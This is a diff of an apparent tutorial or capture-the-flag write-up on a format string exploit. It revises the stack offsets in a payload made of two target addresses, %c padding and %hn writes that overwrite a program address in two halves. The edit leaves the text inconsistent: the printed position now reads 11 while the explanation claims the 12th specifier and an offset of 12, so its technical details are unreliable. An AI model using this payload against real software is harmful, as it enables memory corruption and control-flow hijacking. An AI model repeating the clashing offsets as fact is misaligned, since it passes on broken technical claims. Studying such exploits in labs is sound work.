@@ -156,16 +156,16 @@ The output shows our hex-encoded "AAAA" input:
 at position:
 
 ```text
-12
+11
 ```
 
 Therefore, the correct offset is:
 
 ```text
-11
+12
 ```
 
-> **Why the offset is 11:** The 12th format specifier printed our input. However, because our exploit payload will place two 4-byte target addresses at the very beginning of the format string, those 8 bytes will occupy the space of the 11th and 12th arguments on the stack. This means our data arguments effectively align at stack offsets **11** and **12** for direct parameter access.
+> **Why the offset is 12: The 12th format specifier (the one following the literal "11 ") printed our input. Because our exploit payload will place two 4-byte target addresses at the very beginning of the format string, those 8 bytes will occupy the space of the 12th and 13th arguments on the stack. This means our data arguments effectively align at stack offsets 12 and 13 for direct parameter access (e.g., using %12$n and %13$n).
 
 ---
 
@@ -243,12 +243,12 @@ The payload maps out our parameters sequentially on the stack. The two target ad
 
 | Component | Purpose | Stack Position |
 |---|---|---|
-| `\x12\x98\x04\x08` | High half target address | Offset 11 (`%12$`) |
-| `\x10\x98\x04\x08` | Low half target address | Offset 12 (`%13$`) |
+| `\x12\x98\x04\x08` | High half target address | Offset 12 (`%12$`) |
+| `\x10\x98\x04\x08` | Low half target address | Offset 13 (`%13$`) |
 | `%250c` | Generates 250 characters of padding | N/A |
-| `%11$hn` | Writes cumulative count (258) to index 11 | Points to High Target |
+| `%12$hn` | Writes cumulative count (258) to offset 12 | Points to High Target |
 | `%21570c` | Generates 21,570 additional characters | N/A |
-| `%12$hn` | Writes cumulative count (21828) to index 12 | Points to Low Target |
+| `%13$hn` | Writes cumulative count (21828) to offset 13 | Points to Low Target |
 
 Final payload structure:
 
